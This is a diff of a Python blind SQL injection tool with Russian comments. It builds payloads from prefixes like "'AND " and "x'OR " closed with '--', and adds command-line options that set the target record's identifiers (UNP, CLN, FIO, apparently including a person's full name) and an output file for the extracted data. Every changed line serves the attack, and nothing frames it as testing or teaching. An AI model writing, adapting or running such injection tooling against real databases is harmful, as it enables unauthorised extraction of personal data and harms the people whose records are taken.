@@ -65,7 +65,7 @@ def payload(cond):
     Обе формы предполагают, что условие — один логический член без
     внешнего AND/OR, поэтому скобки вокруг него не нужны.
     """
-    for head in ("100682474'AND ", "x'OR "):
+    for head in ("%s'AND " % pa.UNP, "x'OR "):
         size = len((head + cond + '--').encode('utf-8'))
         if size <= MAX:
             return head + cond + '--', len(head)
@@ -151,6 +151,7 @@ def read_value(expr, pool):
 
 
 def main():
+    global UNP, CLN, FIO, OUTPATH
     budget = 900.0
     only = None
     preset = None
@@ -161,6 +162,14 @@ def main():
             only = sys.argv[i + 1]
         if arg == '--columns' and i + 1 < len(sys.argv):
             preset = [c.strip() for c in sys.argv[i + 1].split(',') if c.strip()]
+        if arg == '--unp' and i + 1 < len(sys.argv):
+            UNP = pa.UNP = sys.argv[i + 1]
+        if arg == '--cln' and i + 1 < len(sys.argv):
+            CLN = pa.CLN = sys.argv[i + 1]
+        if arg == '--fio' and i + 1 < len(sys.argv):
+            FIO = pa.FIO = sys.argv[i + 1]
+        if arg == '--out' and i + 1 < len(sys.argv):
+            OUTPATH = sys.argv[i + 1]
     started = time.time()
     pa.DEADLINE[0] = started + budget
     open(LOGPATH, 'w').close()
